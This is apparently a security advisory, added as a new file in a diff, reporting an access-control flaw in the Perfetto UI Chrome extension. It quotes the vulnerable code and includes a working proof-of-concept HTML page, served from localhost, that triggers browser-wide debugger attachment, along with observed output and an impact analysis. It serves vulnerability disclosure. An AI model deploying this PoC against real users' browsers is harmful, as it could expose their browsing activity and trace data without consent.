@@ -1,0 +1,133 @@
+Perfetto UI extension — unauthorized chrome.debugger access from any localhost page
+
+Vendor of Product:
+Google LLC
+
+Affected Product:
+Perfetto UI 0.0.0.20 Chrome Extension
+
+URL: https://chromewebstore.google.com/detail/perfetto-ui/lfmkphfpdbjijhpomgecfikhfohaoine
+
+Vulnerability type: Improper Access Control
+
+Details
+
+Vulnerability Description
+
+The Perfetto UI Chrome extension (lfmkphfpdbjijhpomgecfikhfohaoine) accepts external connections via chrome.runtime.onConnectExternal from pages matching its externally_connectable manifest patterns, including localhost and 127.0.0.1. However, the extension does not validate port.sender.url or port.sender.origin before processing incoming messages. As a result, any attacker-controlled page served from localhost can invoke privileged extension commands with the same trust level as the legitimate Perfetto UI.
+
+Several commands, including GetCategories and GetTrackEventDescriptor, require no meaningful authorization checks and reach logic that triggers chrome.debugger.attach({ targetId: 'browser' }). This attaches the Chrome debugger API to the entire browser process rather than a single tab, granting highly privileged browser-scoped debugging access through the extension.
+
+Vulnerable code in ui/src/chrome_extension/index.ts:
+
+// Connection accepted from any matching origin — no further validation
+chrome.runtime.onConnectExternal.addListener((port) => {
+  chromeTraceController = new ChromeTracingController(port);
+  port.onMessage.addListener(onUIMessage);
+});
+
+// Sender origin/url is never inspected
+function onUIMessage(message, port) {
+  if (message.method === 'ExtensionVersion') {
+    port.postMessage({ version: chrome.runtime.getManifest().version });
+    return;
+  }
+  const requestDataArray = message.requestData
+    ? binaryDecode(message.requestData)
+    : new Uint8Array();
+  chromeTraceController.handleCommand(message.method, requestDataArray);
+}
+
+Relevant debugger attachment path in devtools_socket.ts:
+
+attachToBrowser(then) {
+  this.attachToTarget({ targetId: 'browser' }, then);
+}
+
+attachToTarget(target, then) {
+  chrome.debugger.attach(target, '1.3', () => {
+    this.target = target;
+    this.openCallback();
+    then();
+  });
+}
+
+Attack Preconditions
+
+Victim has the Perfetto UI extension installed
+Attacker can get the victim to open any attacker-controlled page served from localhost or 127.0.0.1
+No user interaction beyond opening the page is required
+
+Reproduction Steps / PoC
+
+Environment: Chrome 133, Perfetto UI extension v0.0.0.20, macOS
+
+Step 1 — Install the extension
+
+Install from the Chrome Web Store:
+https://chromewebstore.google.com/detail/perfetto-ui/lfmkphfpdbjijhpomgecfikhfohaoine
+
+Step 2 — Serve the PoC from localhost
+
+cat > poc.html << 'EOF2'
+<script>
+const port = chrome.runtime.connect('lfmkphfpdbjijhpomgecfikhfohaoine');
+port.onMessage.addListener(msg => {
+  if (msg.type === 'GetCategoriesResponse') {
+    document.body.innerText =
+      'chrome.debugger.attach() triggered from localhost!\n' +
+      'Categories (' + msg.categories.length + '):\n' +
+      JSON.stringify(msg.categories, null, 2);
+  }
+});
+port.postMessage({ method: 'GetCategories' });
+</script>
+EOF2
+
+python3 -m http.server 8888
+
+Step 3 — Open in Chrome
+
+http://localhost:8888/poc.html
+
+Observed output:
+
+chrome.debugger.attach() triggered from localhost!
+Categories (247):
+[
+  "AccountFetcherService",
+  "Blob",
+  "CacheStorage",
+  "CameraStream",
+  "FileSystem",
+  "GAMEPAD",
+  "IndexedDB",
+  "SiteEngagement",
+  "accessibility",
+  "android_ui_jank",
+  ...
+]
+
+The GetCategoriesResponse confirms that chrome.debugger.attach({ targetId: 'browser' }) was successfully triggered from a localhost page without validating the sender origin.
+
+Attack scenario
+
+Impact
+
+Any page served from localhost can exploit this vulnerability without meaningful user interaction. This includes malicious local development tools, attacker-supplied HTML hosted through a local server, or applications that can cause the browser to load attacker-controlled content from localhost.
+
+A successful attacker gains:
+
+Unauthorized browser-scoped debugger attachment
+The extension invokes chrome.debugger.attach({ targetId: 'browser' }) on behalf of the attacker, exposing privileged debugger functionality normally unavailable to arbitrary web content.
+
+Information disclosure through browser tracing
+By following initial commands such as GetCategories with tracing-related commands like EnableTracing and ReadBuffers, an attacker may capture sensitive browser trace data. Depending on the victim's activity, this can expose JavaScript call stacks, internal URLs, authenticated endpoints, navigation history, timings, and other browser process events.
+
+Extension presence detection
+The ExtensionVersion command allows an attacker to determine whether the Perfetto UI extension is installed before attempting the full exploit chain.
+
+Confidentiality impact is high because sensitive trace data from active browser activity may be disclosed without the victim's knowledge or consent. Integrity impact also exists because privileged extension functionality intended only for trusted Perfetto UI contexts becomes available to unauthorized localhost origins.
+
+Discoverer(s)/Credits info
+Rafael Fontes Souza & Ivan Fontes
